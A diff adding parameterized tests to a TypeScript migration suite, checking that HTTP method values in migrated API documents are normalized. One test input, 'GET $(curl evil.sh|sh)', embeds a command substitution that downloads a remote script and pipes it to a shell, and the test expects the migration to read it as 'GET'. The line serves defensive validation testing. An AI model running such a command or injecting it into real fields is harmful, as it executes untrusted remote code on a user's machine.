@@ -57,6 +57,22 @@ describe('migrateApiDocument', () => {
     expect(after).toEqual({ ...before, version: 2 });
   });
 
+  it.each([
+    ['a shell command', 'GET $(curl evil.sh|sh)', 'GET'],
+    ['an unknown method', 'PURGE', 'GET'],
+    ['not a string', 42, 'GET'],
+    ['lower case', 'patch', 'PATCH'],
+  ])(
+    'migrateApiDocument_aMethodThatIs_%s_isReadAs_%s',
+    (_name: string, written: unknown, read: string) => {
+      const after: ApiDocument = migrateApiDocument(
+        versionOne({ requests: [request({ method: written as ApiRequest['method'] })] }),
+      );
+
+      expect(after.requests[0].method).toBe(read);
+    },
+  );
+
   it('migrateApiDocument_keepsACollectionsTls_andARequestsNewSettings', () => {
     const tls: NonNullable<ApiDocument['folders'][number]['tls']> = {
       clientCertificates: [
